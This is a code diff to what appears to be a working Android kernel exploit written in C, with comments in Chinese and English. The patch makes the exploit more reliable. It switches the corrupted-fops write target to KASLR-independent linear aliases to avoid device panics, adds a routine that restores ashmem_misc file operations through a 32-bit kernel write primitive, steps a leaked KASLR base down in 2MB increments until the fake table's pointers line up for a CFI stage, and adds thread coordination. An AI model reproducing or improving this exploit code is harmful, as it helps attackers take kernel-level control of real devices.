@@ -51,7 +51,15 @@ static void build_exp_buffer_fops(uint64_t *buf) {
   buf[EXP_W_TREE_PC]       = fake_fops;  /* +0x00: 不可控, 内核残留 */
   buf[EXP_W_TREE_RIGHT]    = 0;
   // buf[EXP_W_TREE_LEFT] =   kaslr_image_addr(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE);
-  buf[EXP_W_TREE_LEFT]     = kaslr_image_addr(ASHMEM_MISC_FOPS);    /* +0x10: 目标地址 */
+  /*
+   * 写目标使用 P0 线性别名（data_addr），而非 kaslr_image_addr：
+   * 别名地址是编译期确定的（不随 KASLR 变化），且与规范地址指向
+   * 同一物理页（cache-coherent）。这消除了对 perf 泄漏的 kaslr 精度
+   * 的依赖——kaslr 有误差时，写目标不再落到错误的内核内存（曾导致
+   * 设备 panic 重启），最多是 ashmem_misc 未被改写（CFI 阶段 EINVAL，
+   * 可安全重试）。
+   */
+  buf[EXP_W_TREE_LEFT]     = data_addr(ASHMEM_MISC_FOPS);    /* +0x10: 目标地址 */
 
 
   buf[EXP_W_PI_TREE_PC]    = 0;
@@ -146,8 +154,48 @@ uint64_t slide_read_stext(void) {
              getpid(), (unsigned long long)stext);
   return stext;
 }
+/* Worker-stop flag, matching the upstream cfi_worker_thread pattern:
+ * the main loop signals stop once the CFI stage completes so the worker
+ * exits cleanly and can be joined. */
+atomic_int cfi_worker_stop;
+
+/* Main-thread fops restore request. The 32-bit write primitive must run
+ * on the main thread (it uses the fake_* globals that the main loop also
+ * updates), so try_cfi_stage asks the main loop to restore ASHMEM_MISC_FOPS
+ * when a round failed with a leftover fake_fops installed. */
+atomic_int fops_restore_request;
+atomic_int fops_restore_done;
+
+/* Restore ASHMEM_MISC_FOPS to the real ashmem_fops using the 32-bit write
+ * primitive. Both target and value use P0 aliases, so this does NOT depend
+ * on KASLR accuracy (the configfs-based restore routes through the fake
+ * table's ioctl pointer, which is text_addr() -> broken when KASLR is off). */
+int restore_ashmem_fops_via_exp32(void) {
+  if (!fake_fops || !page_base) {
+    return 0;
+  }
+  uint64_t exp_buffer[128];
+  build_exp_buffer_fops(exp_buffer);
+  exp_buffer[EXP_W_TREE_PC] = p0_data_alias(ASHMEM_FOPS);
+  int ret = exp_stack_once(exp_buffer);
+  pr_info("restore fops via exp32 ret=%d value=%016llx\n", ret,
+          (unsigned long long)p0_data_alias(ASHMEM_FOPS));
+  return ret == 0;
+}
+
+/* Ask the main loop to restore fops; bounded wait. Returns 1 if serviced. */
+int request_fops_restore(void) {
+  atomic_store(&fops_restore_done, 0);
+  atomic_store(&fops_restore_request, 1);
+  for (int i = 0; i < 300 && !atomic_load(&fops_restore_done); i++) {
+    usleep(100 * 1000);
+  }
+  return atomic_load(&fops_restore_done);
+}
+
 static void *cfi_thread(void *arg __attribute__((unused))){
-  while (!atomic_load(&cfi_stage_done)) {
+  int consecutive_fail = 0;
+  while (!atomic_load(&cfi_stage_done) && !atomic_load(&cfi_worker_stop)) {
     atomic_store(&fake_fops_request, 1);
     atomic_store(&fake_fops_done, 0);
     while (!atomic_load(&fake_fops_done)){
@@ -155,16 +203,39 @@ static void *cfi_thread(void *arg __attribute__((unused))){
     }
     pr_info("enter CFI stage\n");
     try_cfi_stage();
+    if (atomic_load(&cfi_stage_done)) {
+      break;
+    }
+    /*
+     * KASLR calibration: the perf leak can overestimate _text (the
+     * sampled lowest function is above _text), which breaks the fake
+     * table's text_addr() pointers (CFI write EINVAL, open ENXIO).
+     * Step the base down 2MB per two failures until the pointers line
+     * up. leak_kernel_base() later recomputes the exact base on success.
+     */
+    if (++consecutive_fail % 2 == 0) {
+      kaslr_base -= (1ULL << 21);
+      kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
+      pr_info("kaslr calibration: base=%016llx slide=%016llx\n",
+              (unsigned long long)kaslr_base,
+              (unsigned long long)kaslr_slide);
+    }
   }
+  return NULL;
 }
 void run_main_route_threads(void) {
   pthread_t cfi;
+  atomic_store(&cfi_worker_stop, 0);
   pthread_create(&cfi, NULL, cfi_thread, NULL);
   while (!atomic_load(&cfi_stage_done)) {
     if (atomic_exchange(&pipe_prepare_request, 0)) {
       pr_info("prepare_pipe_buffer_page\n");
       pipebuf_page_base = prepare_pipe_buffer_page();
       atomic_store(&pipe_prepare_done, 1);
+    }
+    if (atomic_exchange(&fops_restore_request, 0)) {
+      restore_ashmem_fops_via_exp32();
+      atomic_store(&fops_restore_done, 1);
     }
     if (atomic_exchange(&fake_fops_request, 0)) {
 
@@ -176,6 +247,8 @@ void run_main_route_threads(void) {
     }
     usleep(10000);
   }
+  atomic_store(&cfi_worker_stop, 1);
+  pthread_join(cfi, NULL);
 }
 
 int run_exploit(int argc, char **argv) {
